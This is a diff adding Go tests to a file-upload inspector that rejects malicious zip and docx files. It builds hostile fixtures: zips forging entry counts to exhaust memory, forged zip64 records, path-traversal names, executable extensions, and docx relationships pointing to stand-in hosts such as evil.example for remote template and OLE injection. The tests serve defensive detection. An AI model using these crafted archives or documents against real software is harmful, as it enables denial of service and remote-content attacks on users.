@@ -4,6 +4,7 @@ import (
 	"archive/zip"
 	"bytes"
 	"compress/flate"
+	"encoding/binary"
 	"hash/crc32"
 	"io/fs"
 	"strings"
@@ -244,6 +245,180 @@ func TestInspect_ZipDeflatedEmptyDir_Pass(t *testing.T) {
 	}
 	if v := Inspect("a.zip", zipData, DefaultZipLimits); v.Reject != RejectNone {
 		t.Errorf("got %q (%s), want pass", v.Reject, v.Detail)
+	}
+}
+
+// cdOnlyZip is a zip of n empty central-directory records (46 bytes each, no
+// local data) whose end record declares `declared` of them. archive/zip reads
+// records until the signature stops matching and compares only the low 16
+// bits with the declared count, so a lie of n mod 65536 gets through it.
+func cdOnlyZip(n int, declared uint16) []byte {
+	var b bytes.Buffer
+	b.WriteString("PK\x03\x04") // sniffs as application/zip
+	b.Write(make([]byte, 26))
+	off := b.Len()
+	rec := make([]byte, 46)
+	copy(rec, "PK\x01\x02")
+	for range n {
+		b.Write(rec)
+	}
+	eocd := make([]byte, 22)
+	copy(eocd, "PK\x05\x06")
+	binary.LittleEndian.PutUint16(eocd[8:], declared)
+	binary.LittleEndian.PutUint16(eocd[10:], declared)
+	binary.LittleEndian.PutUint32(eocd[12:], uint32(b.Len()-off))
+	binary.LittleEndian.PutUint32(eocd[16:], uint32(off))
+	b.Write(eocd)
+	return b.Bytes()
+}
+
+// toZip64 rewrites a zip written by archive/zip (no comment) into zip64 form:
+// a zip64 end record + locator, and sentinels in the classic end record.
+func toZip64(t *testing.T, z []byte, count uint64) []byte {
+	t.Helper()
+	end := len(z) - 22
+	if string(z[end:end+4]) != "PK\x05\x06" {
+		t.Fatal("fixture has a zip comment")
+	}
+	le := binary.LittleEndian
+	size, off := le.Uint32(z[end+12:]), le.Uint32(z[end+16:])
+	out := append([]byte(nil), z[:end]...)
+	rec := make([]byte, 56)
+	copy(rec, "PK\x06\x06")
+	le.PutUint64(rec[4:], 44)
+	le.PutUint16(rec[12:], 45)
+	le.PutUint16(rec[14:], 45)
+	le.PutUint64(rec[24:], count)
+	le.PutUint64(rec[32:], count)
+	le.PutUint64(rec[40:], uint64(size))
+	le.PutUint64(rec[48:], uint64(off))
+	loc := make([]byte, 20)
+	copy(loc, "PK\x06\x07")
+	le.PutUint64(loc[8:], uint64(end))
+	le.PutUint32(loc[16:], 1)
+	eocd := make([]byte, 22)
+	copy(eocd, "PK\x05\x06")
+	le.PutUint16(eocd[8:], 0xffff)
+	le.PutUint16(eocd[10:], 0xffff)
+	le.PutUint32(eocd[12:], 0xffffffff)
+	le.PutUint32(eocd[16:], 0xffffffff)
+	return append(append(append(out, rec...), loc...), eocd...)
+}
+
+// Too many entries must be refused from the raw bytes, before zip.NewReader
+// allocates a File per record (~600K empty entries were +127MB of heap).
+func TestInspect_ZipTooManyEntries_RejectedWithoutAllocating(t *testing.T) {
+	cases := map[string][]byte{
+		"declared 60000":               cdOnlyZip(60000, 60000),
+		"65539 records, declares 3":    cdOnlyZip(65536+3, 3),
+		"zip64 declares 5000":          toZip64(t, mkZip(t, map[string]string{"a.txt": "1"}), 5000),
+		"zip64 declares 2^40 (forged)": toZip64(t, mkZip(t, map[string]string{"a.txt": "1"}), 1<<40),
+	}
+	for name, data := range cases {
+		var v Verdict
+		allocs := testing.AllocsPerRun(1, func() { v = Inspect("a.zip", data, DefaultZipLimits) })
+		if v.Reject != RejectArchive || !strings.Contains(v.Detail, "entries") {
+			t.Errorf("%s: got %q (%s), want archive for the entry count", name, v.Reject, v.Detail)
+		}
+		if allocs > 50 {
+			t.Errorf("%s: %v allocations, want the count checked before zip.NewReader", name, allocs)
+		}
+	}
+}
+
+func TestInspect_Zip64SmallArchive_Pass(t *testing.T) {
+	data := toZip64(t, mkZip(t, map[string]string{"README.md": "hi", "src/a.go": "package a"}), 2)
+	if v := Inspect("a.zip", data, DefaultZipLimits); v.Reject != RejectNone {
+		t.Errorf("got %q (%s), want pass", v.Reject, v.Detail)
+	}
+}
+
+func TestInspect_ZipBrokenEndRecords_Archive(t *testing.T) {
+	good := mkZip(t, map[string]string{"a.txt": "1"})
+	badLoc := toZip64(t, good, 1)
+	binary.LittleEndian.PutUint64(badLoc[len(badLoc)-22-20+8:], 1<<62) // locator points past the file
+	noLoc := toZip64(t, good, 1)
+	copy(noLoc[len(noLoc)-22-20:], "XXXX") // sentinels but no zip64 locator
+	cases := map[string][]byte{
+		"no end record":          []byte("PK\x03\x04" + strings.Repeat("\x00", 100)),
+		"zip64 locator past EOF": badLoc,
+		"zip64 sentinel, no loc": noLoc,
+		"truncated end comment":  append(good[:len(good)-2:len(good)-2], 0xff, 0xff),
+	}
+	for name, data := range cases {
+		if v := Inspect("a.zip", data, DefaultZipLimits); v.Reject != RejectArchive {
+			t.Errorf("%s: got %q (%s), want archive", name, v.Reject, v.Detail)
+		}
+	}
+}
+
+// ".." is only traversal as a whole path segment (extraction also strips
+// trailing dots and spaces, so "... " counts); inside a name it is harmless.
+func TestInspect_ZipDotsInsideName_Pass(t *testing.T) {
+	for _, entry := range []string{"report..v2.pdf", "docs/a..b/c.txt", "...txt"} {
+		if v := Inspect("a.zip", mkZip(t, map[string]string{entry: "x"}), DefaultZipLimits); v.Reject != RejectNone {
+			t.Errorf("%q: got %q (%s), want pass", entry, v.Reject, v.Detail)
+		}
+	}
+	for _, entry := range []string{"a/../b.txt", "../x", "a/.../b", "a/.. /b", "x/.."} {
+		if v := Inspect("a.zip", mkZip(t, map[string]string{entry: "x"}), DefaultZipLimits); v.Reject != RejectArchive {
+			t.Errorf("%q: got %q, want archive", entry, v.Reject)
+		}
+	}
+}
+
+func TestInspect_ZipMoreExecutableTypes_Archive(t *testing.T) {
+	for _, entry := range []string{"a.pif", "b.CPL", "c.reg", "d.msp", "e.chm", "f.xll", "g.url", "h.scf", "i.img", "j.vhd", "k.VHDX", "l.msix", "m.appx"} {
+		if v := Inspect("a.zip", mkZip(t, map[string]string{entry: "x"}), DefaultZipLimits); v.Reject != RejectArchive {
+			t.Errorf("%q: got %q, want archive", entry, v.Reject)
+		}
+	}
+}
+
+const relsHead = `<?xml version="1.0" encoding="UTF-8" standalone="yes"?>` +
+	`<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">`
+
+func relsPart(rels ...string) string { return relsHead + strings.Join(rels, "") + `</Relationships>` }
+
+func relOf(kind, target, mode string) string {
+	r := `<Relationship Id="rId9" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/` + kind + `" Target="` + target + `"`
+	if mode != "" {
+		r += ` TargetMode="` + mode + `"`
+	}
+	return r + `/>`
+}
+
+func docxWith(t *testing.T, part, body string) []byte {
+	return mkZip(t, map[string]string{"[Content_Types].xml": "<Types/>", "word/document.xml": "<w:document/>", part: body})
+}
+
+// Word follows these to a remote target on open (template injection, remote
+// OLE / frames / subdocuments). Hyperlinks and internal targets stay allowed.
+func TestInspect_DocxExternalRelationship_Active(t *testing.T) {
+	for name, data := range map[string][]byte{
+		"remote template": docxWith(t, "word/_rels/settings.xml.rels", relsPart(relOf("attachedTemplate", "http://evil.example/t.dotm", "External"))),
+		"remote ole":      docxWith(t, "word/_rels/document.xml.rels", relsPart(relOf("hyperlink", "https://a.example", "External"), relOf("oleObject", "\\\\evil\\share\\x.bin", "External"))),
+		"remote frame":    docxWith(t, "word/_rels/webSettings.xml.rels", relsPart(relOf("frame", "http://evil.example/f", "External"))),
+		"remote subdoc":   docxWith(t, "word/_rels/document.xml.rels", relsPart(relOf("subDocument", "http://evil.example/s.docx", "External"))),
+		"unparseable":     docxWith(t, "word/_rels/document.xml.rels", relsHead+`<Relationship Type="x"`),
+		"oversized":       docxWith(t, "word/_rels/document.xml.rels", relsPart(strings.Repeat(" ", 1<<20))),
+	} {
+		if v := Inspect("a.docx", data, DefaultZipLimits); v.Reject != RejectActive {
+			t.Errorf("%s: got %q (%s), want active_content", name, v.Reject, v.Detail)
+		}
+	}
+}
+
+func TestInspect_DocxHyperlinksAndInternalRels_Pass(t *testing.T) {
+	body := relsPart(relOf("hyperlink", "https://figma.com/file/x", "External"), relOf("attachedTemplate", "Normal.dotm", ""),
+		relOf("image", "media/image1.png", ""))
+	for name, data := range map[string][]byte{
+		"document rels": docxWith(t, "word/_rels/document.xml.rels", body),
+		"with BOM":      docxWith(t, "word/_rels/document.xml.rels", "\xef\xbb\xbf"+body),
+	} {
+		if v := Inspect("a.docx", data, DefaultZipLimits); v.Reject != RejectNone {
+			t.Errorf("%s: got %q (%s), want pass", name, v.Reject, v.Detail)
+		}
 	}
 }
 
